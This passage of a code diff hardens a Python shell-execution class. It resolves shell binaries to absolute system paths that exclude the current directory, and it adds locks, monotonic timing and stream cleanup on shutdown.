+                    continue
+                if resolved_entry.lower() in cwd_dirs:
+                    continue
+                for cname in candidate_names:
+                    cand = os.path.join(resolved_entry, cname)
+                    if os.path.isfile(cand) and not _is_in_cwd(cand):
+                        return os.path.normpath(cand)
+            return None
+
+        # POSIX: search PATH directories excluding empty/'.'/CWD entries
+        for entry in os.environ.get("PATH", "").split(os.pathsep):
+            entry = entry.strip()
+            if not entry or entry in {".", "./"}:
+                continue
+            try:
+                resolved_entry = str(Path(entry).resolve())
+            except OSError:
+                continue
+            if resolved_entry in cwd_dirs:
+                continue
+            cand = os.path.join(resolved_entry, cleaned)
+            if os.path.isfile(cand) and os.access(cand, os.X_OK) and not _is_in_cwd(cand):
+                return os.path.normpath(cand)
+        return None
+
     def _build_shell_command(self, command: str, shell: str) -> tuple:
-        """Build platform-specific shell command."""
+        """Build platform-specific shell command with absolute system executable."""
         from core.shell_syntax import shell_name
         dialect = shell_name(shell)
-        executable = shutil.which(shell)
+        executable = self._resolve_system_binary(shell)
         if executable is None:
             raise FileNotFoundError(f"Requested shell is not installed: {shell}")
         if self._system == "Windows":
-            lower = command.strip().lower()
-            # If the command already explicitly invokes a shell or WSL, execute it as a raw string
-            # to prevent subprocess.Popen quote mangling and double-evaluation.
-            if lower.startswith("powershell ") or lower.startswith("pwsh ") or lower.startswith("cmd ") or lower.startswith("wsl ") or lower.startswith("wsl.exe "):
-                return (command, None)
+            stripped = command.strip()
+            lower = stripped.lower()
+            # If the command already explicitly invokes a shell or WSL, resolve the binary to
+            # an absolute system path (excluding CWD) and pass executable= to CreateProcessW.
+            for prefix in (
+                "powershell.exe ", "powershell ",
+                "pwsh.exe ", "pwsh ",
+                "cmd.exe ", "cmd ",
+                "wsl.exe ", "wsl ",
+            ):
+                if lower.startswith(prefix):
+                    head_token = stripped[:len(prefix) - 1]
+                    rest = stripped[len(prefix) - 1:]
+                    resolved_head = self._resolve_system_binary(head_token)
+                    if resolved_head is None:
+                        raise FileNotFoundError(f"Requested shell is not installed: {head_token}")
+                    return (subprocess.list2cmdline([resolved_head]) + rest, resolved_head)
 
         if dialect in {"powershell", "pwsh"}:
             script = "[Console]::OutputEncoding = [System.Text.UTF8Encoding]::new($false); $OutputEncoding = [Console]::OutputEncoding; " + command
             # Pass a single literal argv element through Popen(shell=False).
             # EncodedCommand makes PowerShell serialize redirected errors as
             # CLIXML; Command preserves text streams and native script status.
-            return ([executable, "-NoProfile", "-NonInteractive", "-Command", script], None)
+            return ([executable, "-NoProfile", "-NonInteractive", "-Command", script], executable)
         if dialect == "cmd":
             # CMD does not use the C runtime's backslash-escaped quote rules.
             # Popen(list) would turn embedded quotes into \" and change paths.
-            return (subprocess.list2cmdline([executable]) + ' /d /s /c "chcp 65001>nul & ' + command + '"', None)
+            return (subprocess.list2cmdline([executable]) + ' /d /s /c "chcp 65001>nul & ' + command + '"', executable)
         if dialect in {"bash", "sh", "zsh", "fish", "dash", "ksh"}:
-            return ([executable, "-c", command], None)
+            return ([executable, "-c", command], executable)
         raise ValueError(f"Unsupported shell: {shell}")
 
     def _build_env(self, overrides: dict | None = None) -> dict:
         """Build execution environment with custom vars and overrides."""
-        env = self._env.copy()
-        env.update(self._custom_env)
+        with self._state_lock:
+            env = self._env.copy()
+            env.update(self._custom_env)
         if overrides:
             env.update(overrides)
         return env
@@ -1224,7 +1456,7 @@ class ShellExecutor:
     def _detect_default_shell(self) -> str:
         """Auto-detect the best available shell."""
         if self._system == "Windows":
-            if shutil.which("pwsh"):
+            if self._resolve_system_binary("pwsh"):
                 return "pwsh"
             return "powershell"
         else:
@@ -1237,10 +1469,12 @@ class ShellExecutor:
         """Take file state snapshot before destructive command."""
         files = {}
         total_size = 0
+        with self._state_lock:
+            cwd_snapshot = self._cwd
         for path_str in paths:
             p = Path(path_str)
             if not p.is_absolute():
-                p = Path(self._cwd) / p
+                p = Path(cwd_snapshot) / p
             p = p.absolute()
             try:
                 if self._has_link_component(p):
@@ -1266,7 +1500,7 @@ class ShellExecutor:
             timestamp=time.time(),
             files=files,
             directories_created=[],
-            cwd=self._cwd,
+            cwd=cwd_snapshot,
             description=f"Before: {command[:80]}",
         )
 
@@ -1328,6 +1562,8 @@ class ShellExecutor:
 
     def get_snapshots(self) -> list[dict]:
         """Get list of available undo snapshots with metadata."""
+        with self._snapshot_lock:
+            snapshots = list(reversed(self._snapshots))
         return [
             {
                 "id": s.snapshot_id,
@@ -1337,42 +1573,61 @@ class ShellExecutor:
                 "age_s": round(time.time() - s.timestamp),
                 "description": s.description,
             }
-            for s in reversed(self._snapshots)
+            for s in snapshots
         ]
 
     # ── Helper Methods ─────────────────────────────────────
 
     def _make_error_result(self, command: str, code: int, error: str, start_time: float, shell: str) -> ExecutionResult:
         """Create an error ExecutionResult."""
+        with self._state_lock:
+            cwd = self._cwd
         return ExecutionResult(
             command=command, exit_code=code, stdout="", stderr=error,
-            duration_ms=round((time.time() - start_time) * 1000, 1),
-            shell=shell, cwd=self._cwd, status=ExecutionStatus.FAILED,
+            duration_ms=round(max(0.0, time.monotonic() - start_time) * 1000, 1),
+            shell=shell, cwd=cwd, status=ExecutionStatus.FAILED,
         )
 
     def _make_timeout_result(self, command: str, timeout: int, start_time: float, shell: str) -> ExecutionResult:
         """Create a timeout ExecutionResult."""
+        with self._state_lock:
+            cwd = self._cwd
         return ExecutionResult(
             command=command, exit_code=-1, stdout="",
             stderr=f"Command timed out after {timeout}s — process terminated",
-            duration_ms=round((time.time() - start_time) * 1000, 1),
-            shell=shell, cwd=self._cwd,
+            duration_ms=round(max(0.0, time.monotonic() - start_time) * 1000, 1),
+            shell=shell, cwd=cwd,
             status=ExecutionStatus.TIMEOUT, was_timeout=True,
         )
 
     def _make_cancelled_result(self, command: str, start_time: float, shell: str) -> ExecutionResult:
         """Create a cancelled ExecutionResult."""
+        with self._state_lock:
+            cwd = self._cwd
         return ExecutionResult(
             command=command, exit_code=-2, stdout="",
             stderr="Command cancelled by user",
-            duration_ms=round((time.time() - start_time) * 1000, 1),
-            shell=shell, cwd=self._cwd,
+            duration_ms=round(max(0.0, time.monotonic() - start_time) * 1000, 1),
+            shell=shell, cwd=cwd,
             status=ExecutionStatus.CANCELLED, was_cancelled=True,
         )
 
     def shutdown(self):
-        """Cleanup on shutdown — kill all background jobs."""
-        for job in self._bg_jobs.values():
+        """Cleanup on shutdown — kill all background jobs and close streams."""
+        with self._state_lock:
+            jobs = list(self._bg_jobs.values())
+            self._bg_jobs.clear()
+        for job in jobs:
             if job.is_running:
                 self._terminate_process(job.process)
-        self._bg_jobs.clear()
+            for stream in (
+                getattr(job.process, "stdin", None),
+                getattr(job.process, "stdout", None),
+                getattr(job.process, "stderr", None),
+            ):
+                if stream is not None:
+                    try:
+                        stream.close()
+                    except OSError:
+                        pass
+        self._cleanup_pending_temp_files()
